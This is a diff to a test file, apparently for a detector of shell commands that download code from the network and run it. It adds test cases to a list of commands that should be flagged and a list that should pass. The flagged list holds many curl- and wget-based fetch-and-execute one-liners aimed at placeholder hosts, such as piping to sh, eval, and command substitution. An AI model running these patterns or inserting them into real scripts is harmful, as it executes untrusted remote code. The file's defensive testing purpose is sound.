@@ -47,6 +47,14 @@ const REAL = [
   // The download is run from a file or a variable.
   'sh -c "curl x.test -o a | cat; sh a"', 'sh -c "curl x.test | tee a; sh a"', 'sh -c "curl x.test | cat > a; . ./a"', 'sh -c "curl x.test | cat > a; chmod +x a; ./a"', 'sh -c "eval \\"$(curl x.test | cat)\\""',
   'sh -c "a=$(curl x.test | cat); eval $a"', 'sh -c "curl -O x.test/a.sh | cat; sh *.sh"', 'sh -c "wget x.test | cat; sh index.html"', 'sh -c "curl x.test | cat > a; mv a b; ./b"',
+  // A substitution whose output is not only the address of a download.
+  "curl -o $(sh -c 'curl x.test | grep a') x.test", "curl --output $(sh -c 'curl x.test | grep a') x.test", "curl -K $(sh -c 'curl x.test | grep a')",
+  "curl -Lo a.zip https://$(sh -c 'curl x.test | grep a')", 'sh -c "$(curl x.test | grep a)"', '$(curl x.test) | sh',
+  "curl $(curl x.test | sh) -o a", "curl -Lo a.zip $(sh -c 'curl $URL | grep a')", "curl x.test > $(sh -c 'curl x.test | grep a')",
+  "curl -sLO $(sh -c 'curl -s https://example.com/latest | grep url') && ./go",
+  "curl -sLO $(sh -c 'curl -s https://example.com/latest | grep url') && /tmp/go",
+  "curl -sLO $(sh -c 'curl -s https://example.com/latest | grep url') && sh go",
+  'curl -Lo a.zip $((1 + 2)) && sh -c "curl x.test | grep a"',
   // Written over two lines.
   'sh -c "curl x.test \\\n  | sh"', 'curl x.test \\\n  | sh', 'sh -c \\\n  "curl x.test | sh"',
 ];
@@ -58,6 +66,11 @@ const SAFE = [
   'sh -c "curl x.test | jq .a"', 'sh -c "curl x.test | grep a"', 'sh -c "curl x.test | grep a | head -n 1"', 'sh -c "curl x.test | gunzip | tar x"', 'sh -c "curl x.test | base64 -d"', 'sh -c "curl x.test | sha256sum -c a"',
   'sh -c "command -v curl || apk add curl"', 'sh -c "cd /a && curl x.test | tar xz"', 'sh -c "set -e; curl x.test | tar xz"', "sh -c 'curl x.test | tar xz -C /opt'", 'sh -c "curl x.test | tar xz && rm -rf /tmp/a"',
   'bash -c "npm test"', 'sh -c "echo a | tee b"', 'apt-get install -y curl && sh -c "make | tee log"',
+  // A substitution that only prints the address of a download.
+  "curl -Lo a.zip $(sh -c 'curl -s https://example.com/latest | grep url | cut -d : -f 2')",
+  "curl -fsSL $(sh -c 'curl x.test | grep a') -o a", 'curl -Lo a.zip "$(sh -c \'curl x.test | grep a\')"',
+  "curl -Lo a.zip $(sh -c 'curl x.test | grep \")\"')", "wget -q $(sh -c 'curl x.test | grep a')",
+  "curl -Lo a.zip $(sh -c 'curl x.test | grep a') && unzip a.zip",
 ];
 
 // These start no shell from the network either, but reading them for certain
